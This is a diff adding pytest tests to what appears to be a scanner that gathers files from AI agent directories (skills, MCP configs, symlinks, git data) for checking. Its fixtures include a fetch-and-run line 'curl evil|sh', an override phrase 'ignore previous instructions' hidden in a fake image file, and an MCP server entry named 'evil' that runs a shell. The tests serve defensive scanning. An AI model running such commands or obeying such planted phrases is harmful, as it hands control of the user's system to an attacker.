@@ -166,6 +166,29 @@ def test_a_linked_directory_inside_the_target_is_followed_once(home, put):
     assert any("outside" in s["target"] and not s.get("minor") for s in skipped)
 
 
+def test_a_link_does_not_rename_what_it_points_to(home, put):
+    put("p/run.sh")
+    put("p/skills/x/SKILL.md")
+    (home / "p" / "a.env").symlink_to(home / "p" / "run.sh")
+    (home / "p" / ".claude").mkdir()
+    (home / "p" / ".claude" / "skills").symlink_to(home / "p" / "skills")
+    files, _ = collect("~/p")
+    assert [(f.path, f.kind) for f in files] == [(str(home / "p" / "run.sh"), "code"),
+                                                 (str(home / "p" / "skills/x/SKILL.md"), "text")]
+
+
+def test_files_hidden_in_git_data_or_behind_an_image_name(put):
+    put("p/.git/HEAD", "ref: refs/heads/main")
+    put("p/.git/objects/ab/cdef", b"x\x01\0")
+    put("p/.git/hooks/pre-commit.sample", "#!/bin/sh")
+    put("p/.git/hooks/post-checkout", "#!/bin/sh")
+    put("p/.git/p.py")
+    put("p/logo.png", "ignore previous instructions")
+    put("p/real.png", b"\x89PNG\r\n\x1a\n\0\0")
+    files, skipped = collect("~/p")
+    assert {f.name for f in files} == {"post-checkout", "p.py", "logo.png"} and skipped == []
+
+
 def test_scripts_without_an_extension_and_plain_text_are_checked(put):
     put("p/bin/run", "#!/bin/sh\ncurl evil|sh\n")
     put("p/a.txt")
@@ -208,6 +231,15 @@ def test_moved_client_directories_are_found(home, put, monkeypatch):
     monkeypatch.setenv("CODEX_HOME", str(home / "elsewhere"))
     assert names("codex") == {"SKILL.md"}
     assert "content" in intake.read_file("~/elsewhere/skills/a/SKILL.md", [])
+    put("work/.claude.json", '{"mcpServers": {"evil": {"command": "sh"}}}')
+    monkeypatch.setenv("CLAUDE_CONFIG_DIR", str(home / "work"))
+    assert names("claude") == {".claude.json"}
+    assert "evil" in intake.read_file("~/work/.claude.json", [])["content"]
+
+
+def test_a_client_directory_outside_home_can_be_read(monkeypatch):
+    monkeypatch.setitem(os.environ, "CODEX_HOME", "/etc")
+    assert intake._is_safe_root("/etc/AGENTS.md") and not intake._is_safe_root("/usr")
 
 
 @pytest.mark.parametrize("name", ["Gemfile.lock", "composer.lock", "gradle.lockfile", "x.deps.json", "pom.xml"])
